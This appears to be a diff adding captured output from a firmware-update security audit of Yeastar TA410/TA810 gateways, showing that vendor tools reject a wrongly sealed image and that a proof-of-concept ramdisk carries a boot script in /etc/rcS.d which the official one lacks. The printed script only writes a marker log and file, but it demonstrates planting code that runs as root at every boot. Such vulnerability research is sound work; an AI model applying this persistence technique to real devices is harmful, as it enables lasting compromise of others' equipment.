@@ -1,0 +1,22 @@
+$ python3 shot.py shot_5_emulation.json   (title: controls: wrong password is rejected by the vendor tools; PoC ramdisk carries /etc/rcS.d/S99zz_b0320_poc, the vendor ramdisk does not)
+     1| ## control 1: images/poc_wrongpw.bin - identical content sealed with another password
+>>   2|    skipping: firmware.tar            incorrect password
+>>   3| 1 file skipped because of incorrect password.
+     4| # ysunzip exit code: 82
+     5| Detect new firmware.
+>>   6| [20261228 19:46:47] Unable to found firmware, extract firmware failed
+     7| # firmware_detect exit code: 255
+>>   8| [20261228 19:46:47] Unable to found firmware, extract firmware failed
+     9| 
+    10| ## PoC boot script inside the ramdisk that reached the updater stage (host debugfs, read-only)
+    11| [official] ramdisk sha256 381107ac7d9cf330e869c9dbbe929b331a89b08d532ff01797b86d29a5e651a1  (41943040 bytes)
+>>  12| /etc/rcS.d/S99zz_b0320_poc: File not found by ext2_lookup
+    13| $ "cat /etc/rcS.d/S99zz_b0320_poc" /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Yeastar/TA410_TA810__B03-20/_work/build/rd_check_official.ext2
+>>  14| /etc/rcS.d/S99zz_b0320_poc: File not found by ext2_lookup
+    15| [poc] ramdisk sha256 ec19189920d76fd6cbc94032d548d2aced5d0e9dc2b2588705aea7c1453c1bad  (41943040 bytes)
+    16| $ "cat /etc/rcS.d/S99zz_b0320_poc" /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Yeastar/TA410_TA810__B03-20/_work/build/rd_check_poc.ext2
+>>  17| #!/bin/sh
+    18| # B03-20 PoC marker - this file is not part of any Yeastar release. It lives in the ext2 ramdisk
+    19| # that the vendor updater flashes to /dev/mtd0 and runs at every boot (rcS -> /etc/rcS.d/S??*).
+>>  20| echo "B03-20 POC: attacker code executed at boot as $(id)" >> /var/log/b03_20_poc.log
+    21| touch /persistent/b03_20_poc_ran
